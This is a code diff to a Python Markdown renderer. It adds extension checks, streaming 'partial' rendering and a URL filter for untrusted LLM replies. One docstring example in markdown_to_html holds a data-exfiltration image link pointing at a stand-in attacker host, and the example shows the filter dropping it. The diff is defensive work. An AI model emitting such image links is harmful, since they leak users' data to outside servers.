@@ -1,6 +1,6 @@
 from __future__ import annotations
 
-from typing import Callable, Sequence
+from typing import Callable, Optional, Sequence
 
 from multimark._binding import ffi, lib
 
@@ -12,6 +12,9 @@ _MATH_NODE_TYPE = lib.cmark_gfm_extensions_get_math_node_type()
 
 # Turns the TeX of a math node into HTML: `math_renderer(tex, display)`.
 MathRenderer = Callable[[str, bool], str]
+
+# Decides the URL of a link or image (`None` drops it): `url_filter(url, image)`.
+UrlFilter = Callable[[str, bool], Optional[str]]
 
 # Valid extension names: the GFM extensions plus multimark's TeX math extension.
 VALID_EXTENSIONS = frozenset(
@@ -32,6 +35,33 @@ def _get_extension(name: str):
             raise ValueError(f"Unknown extension: {name!r}")
         _EXT_CACHE[name] = ext
         return ext
+
+
+def _check_extensions(extensions: Sequence[str] | None) -> list[str]:
+    """Check the names given as `extensions=`, and return them in a list (none for `None`)."""
+    if extensions is None:
+        return []
+    # (a string would otherwise be taken a character at a time)
+    if isinstance(extensions, str):
+        raise TypeError(
+            f"`extensions=` takes a list of extension names, like [{extensions!r}], "
+            "not a string"
+        )
+    try:
+        iterator = iter(extensions)
+    except TypeError:
+        raise TypeError(
+            f"`extensions=` takes a list of extension names, got {type(extensions).__name__}"
+        ) from None
+    names = list(iterator)
+    for name in names:
+        if not isinstance(name, str):
+            raise TypeError(f"Extension names must be strings, got {type(name).__name__}")
+        if name not in VALID_EXTENSIONS:
+            raise ValueError(
+                f"Unknown extension: {name!r}. Valid extensions: {sorted(VALID_EXTENSIONS)}"
+            )
+    return names
 
 
 def _build_options(
@@ -85,6 +115,62 @@ def _check_math_renderer(math_renderer: MathRenderer | None, extensions: Sequenc
     """Raise if `math_renderer=` is given without the math extension, which it needs."""
     if math_renderer is not None and "math" not in extensions:
         raise ValueError("`math_renderer=` needs the 'math' extension in `extensions=`")
+
+
+def _heal_partial(text: str, extensions: Sequence[str], footnotes: bool, options: int) -> str:
+    """Close what a partial document leaves open at its end, for `partial=True`."""
+    # (imported here since healing parses with `parse()`, whose module imports this one)
+    from multimark._heal import heal
+
+    footnotes = footnotes or bool(options & lib.CMARK_OPT_FOOTNOTES)
+    return heal(text, extensions=extensions, footnotes=footnotes)
+
+
+def _filter_urls(root, url_filter: UrlFilter) -> None:
+    """Pass the URL of each link and image in a tree through `url_filter`.
+
+    It returns the URL to use, or `None` to drop the link or image, which is then
+    replaced by its text (its children take its place in the tree).
+    """
+    nodes = []
+    it = lib.cmark_iter_new(root)
+    if it == ffi.NULL:
+        raise MemoryError("Failed to create iterator")
+    try:
+        while True:
+            ev = lib.cmark_iter_next(it)
+            if ev == lib.CMARK_EVENT_DONE:
+                break
+            if ev == lib.CMARK_EVENT_ENTER:
+                cur = lib.cmark_iter_get_node(it)
+                kind = lib.cmark_node_get_type(cur)
+                if kind == lib.CMARK_NODE_LINK or kind == lib.CMARK_NODE_IMAGE:
+                    nodes.append((cur, kind == lib.CMARK_NODE_IMAGE))
+    finally:
+        lib.cmark_iter_free(it)
+
+    for node, image in nodes:
+        ptr = lib.cmark_node_get_url(node)
+        url = "" if ptr == ffi.NULL else ffi.string(ptr).decode("utf-8")
+        new = url_filter(url, image)
+        if new is None:
+            _unwrap(node)
+        elif not isinstance(new, str):
+            raise TypeError(f"`url_filter` must return a str or None, got {type(new).__name__}")
+        elif new != url and not lib.cmark_node_set_url(node, new.encode("utf-8")):
+            raise MemoryError("Failed to set a URL")
+
+
+def _unwrap(node) -> None:
+    """Replace a node in its tree with its children, and free it."""
+    child = lib.cmark_node_first_child(node)
+    while child != ffi.NULL:
+        following = lib.cmark_node_next(child)
+        if not lib.cmark_node_insert_before(node, child):
+            raise ValueError("Failed to move a link's text out of it")
+        child = following
+    lib.cmark_node_unlink(node)
+    lib.cmark_node_free(node)
 
 
 def _math_tex(node) -> str:
@@ -180,6 +266,8 @@ def markdown_to_html(
     extensions: Sequence[str] = (),
     options: int = 0,
     math_renderer: MathRenderer | None = None,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render as HTML.
 
@@ -207,8 +295,8 @@ def markdown_to_html(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST before rendering. This can
-        produce slightly cleaner output in edge cases. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     sourcepos : bool
         Include `data-sourcepos` attributes on block-level HTML elements indicating
@@ -245,6 +333,21 @@ def markdown_to_html(
         math (`$$...$$`), and the string it returns is written in the span's place. That
         HTML is written as it is, even when `unsafe=False`. Needs the `"math"` extension.
         By default, this is `None`.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point, for text that can't be
+        trusted (such as an LLM's reply). It's called as `url_filter(url, image)` for
+        each link and image, with its URL and whether it's an image, and returns the URL
+        to use (the same one or another) or `None` to drop the link or image and keep
+        only its text. URLs in raw HTML aren't passed to it, so keep `unsafe=False` when
+        using it. By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -315,8 +418,21 @@ def markdown_to_html(
         math_renderer=lambda tex, display: f"<code>{html.escape(tex)}</code>",
     )
     ```
+
+    Keep links but drop images, so that an untrusted reply can't have the browser fetch
+    anything (an image's URL can carry data away to the server it names):
+
+    ```{python}
+    markdown_to_html(
+        "See [the docs](https://posit.co) ![](https://evil.example/p.png?d=secret)",
+        url_filter=lambda url, image: None if image else url,
+    )
+    ```
     """
+    extensions = _check_extensions(extensions)
     _check_math_renderer(math_renderer, extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, sourcepos, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
@@ -324,6 +440,8 @@ def markdown_to_html(
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         ext_list = lib.cmark_parser_get_syntax_extensions(parser)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             return _render_html(node, opts, ext_list, math_renderer)
         finally:
             lib.cmark_node_free(node)
@@ -333,6 +451,8 @@ def markdown_to_html(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_html(node, opts, ffi.NULL)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -354,6 +474,8 @@ def markdown_to_xml(
     footnotes: bool = False,
     extensions: Sequence[str] = (),
     options: int = 0,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render as XML.
 
@@ -378,7 +500,8 @@ def markdown_to_xml(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     sourcepos : bool
         Include `sourcepos` attributes on elements indicating their line/column
@@ -398,6 +521,19 @@ def markdown_to_xml(
         An integer bitmask of `Options` flags (e.g., `Options.SMART | Options.UNSAFE`).
         Merged via OR with any boolean keyword arguments set to `True`.
         Defaults to `0`.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point. It's called as
+        `url_filter(url, image)` for each link and image, and returns the URL to use or
+        `None` to drop the link or image and keep only its text (see
+        `markdown_to_html()`). By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -426,12 +562,17 @@ def markdown_to_xml(
     markdown_to_xml("# Title\\n\\nBody text\\n", sourcepos=True)
     ```
     """
+    extensions = _check_extensions(extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, sourcepos, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
     if extensions:
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_xml(node, opts)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -446,6 +587,8 @@ def markdown_to_xml(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_xml(node, opts)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -467,6 +610,8 @@ def markdown_to_latex(
     extensions: Sequence[str] = (),
     width: int = 0,
     options: int = 0,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render as LaTeX.
 
@@ -492,7 +637,8 @@ def markdown_to_latex(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     unsafe : bool
         Allow raw HTML to pass through. Since LaTeX is the target format, raw HTML is
@@ -514,6 +660,19 @@ def markdown_to_latex(
         An integer bitmask of `Options` flags (e.g., `Options.SMART | Options.UNSAFE`).
         Merged via OR with any boolean keyword arguments set to `True`.
         Defaults to `0`.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point. It's called as
+        `url_filter(url, image)` for each link and image, and returns the URL to use or
+        `None` to drop the link or image and keep only its text (see
+        `markdown_to_html()`). By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -555,12 +714,17 @@ def markdown_to_latex(
     markdown_to_latex('"Hello," she said --- "goodbye."', smart=True)
     ```
     """
+    extensions = _check_extensions(extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, False, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
     if extensions:
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_latex(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -575,6 +739,8 @@ def markdown_to_latex(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_latex(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -596,6 +762,8 @@ def markdown_to_man(
     extensions: Sequence[str] = (),
     width: int = 0,
     options: int = 0,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render as a groff man page.
 
@@ -620,7 +788,8 @@ def markdown_to_man(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     unsafe : bool
         Allow raw HTML to pass through. Since groff is the target format, raw HTML is
@@ -641,6 +810,19 @@ def markdown_to_man(
         An integer bitmask of `Options` flags (e.g., `Options.SMART | Options.UNSAFE`).
         Merged via OR with any boolean keyword arguments set to `True`.
         Defaults to `0`.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point. It's called as
+        `url_filter(url, image)` for each link and image, and returns the URL to use or
+        `None` to drop the link or image and keep only its text (see
+        `markdown_to_html()`). By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -676,12 +858,17 @@ def markdown_to_man(
     print(markdown_to_man(long_paragraph, width=72))
     ```
     """
+    extensions = _check_extensions(extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, False, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
     if extensions:
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_man(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -696,6 +883,8 @@ def markdown_to_man(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_man(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -717,6 +906,8 @@ def markdown_to_commonmark(
     extensions: Sequence[str] = (),
     width: int = 0,
     options: int = 0,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render back as normalized CommonMark.
 
@@ -743,7 +934,8 @@ def markdown_to_commonmark(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     unsafe : bool
         Allow raw HTML to pass through. By default, this is `False`, which replaces raw
@@ -765,6 +957,19 @@ def markdown_to_commonmark(
         An integer bitmask of `Options` flags (e.g., `Options.SMART | Options.UNSAFE`).
         Merged via OR with any boolean keyword arguments set to `True`.
         Defaults to `0`.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point. It's called as
+        `url_filter(url, image)` for each link and image, and returns the URL to use or
+        `None` to drop the link or image and keep only its text (see
+        `markdown_to_html()`). By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -804,12 +1009,17 @@ def markdown_to_commonmark(
     print(markdown_to_commonmark(long_document, width=80))
     ```
     """
+    extensions = _check_extensions(extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, False, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
     if extensions:
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_commonmark(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -824,6 +1034,8 @@ def markdown_to_commonmark(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_commonmark(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -845,6 +1057,8 @@ def markdown_to_plaintext(
     extensions: Sequence[str] = (),
     width: int = 0,
     options: int = 0,
+    url_filter: UrlFilter | None = None,
+    partial: bool = False,
 ) -> str:
     """Parse CommonMark/GFM and render as plain text.
 
@@ -873,7 +1087,8 @@ def markdown_to_plaintext(
         and `...` to ellipses. By default, this is `False`.
 
     normalize : bool
-        Consolidate adjacent text nodes in the parsed AST. By default, this is `False`.
+        Has no effect, and is kept for compatibility: cmark-gfm always merges adjacent
+        text nodes as it parses. By default, this is `False`.
 
     unsafe : bool
         Raw HTML is always omitted, regardless of this flag. By default, this is
@@ -897,6 +1112,19 @@ def markdown_to_plaintext(
         Merged via OR with any boolean keyword arguments set to `True`.
         Defaults to `0`. `Options.NOBREAKS` converts soft line breaks to spaces and
         disables automatic wrapping.
+
+    url_filter : Callable[[str, bool], str | None] | None
+        A function that decides where links and images can point (see
+        `markdown_to_html()`). Plain text has no URLs in it, so the output is the same
+        either way, but it's accepted so that the same arguments work with every
+        renderer. By default, this is `None`.
+
+    partial : bool
+        Whether the text is a partial document that's still arriving, such as an LLM's
+        reply as it streams in. When `True`, the Markdown left open at its end is closed
+        before rendering (see `heal()`), so that each render looks the way the finished
+        document will. Render the finished document without it. By default, this is
+        `False`.
 
     Keyword Arguments vs. Options Flags
     ------------------------------------
@@ -926,12 +1154,17 @@ def markdown_to_plaintext(
     markdown_to_plaintext("A paragraph with **bold** text. " * 5, width=72)
     ```
     """
+    extensions = _check_extensions(extensions)
+    if partial:
+        text = _heal_partial(text, extensions, footnotes, options)
     opts = _build_options(options, hardbreaks, smart, normalize, False, unsafe, footnotes)
     encoded = text.encode("utf-8")
 
     if extensions:
         node, parser = _parse_with_extensions(encoded, opts, extensions)
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_plaintext(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
@@ -947,6 +1180,8 @@ def markdown_to_plaintext(
         if node == ffi.NULL:
             raise MemoryError("Failed to parse document")
         try:
+            if url_filter is not None:
+                _filter_urls(node, url_filter)
             result_ptr = lib.cmark_render_plaintext(node, opts, width)
             if result_ptr == ffi.NULL:
                 raise MemoryError("Failed to render document")
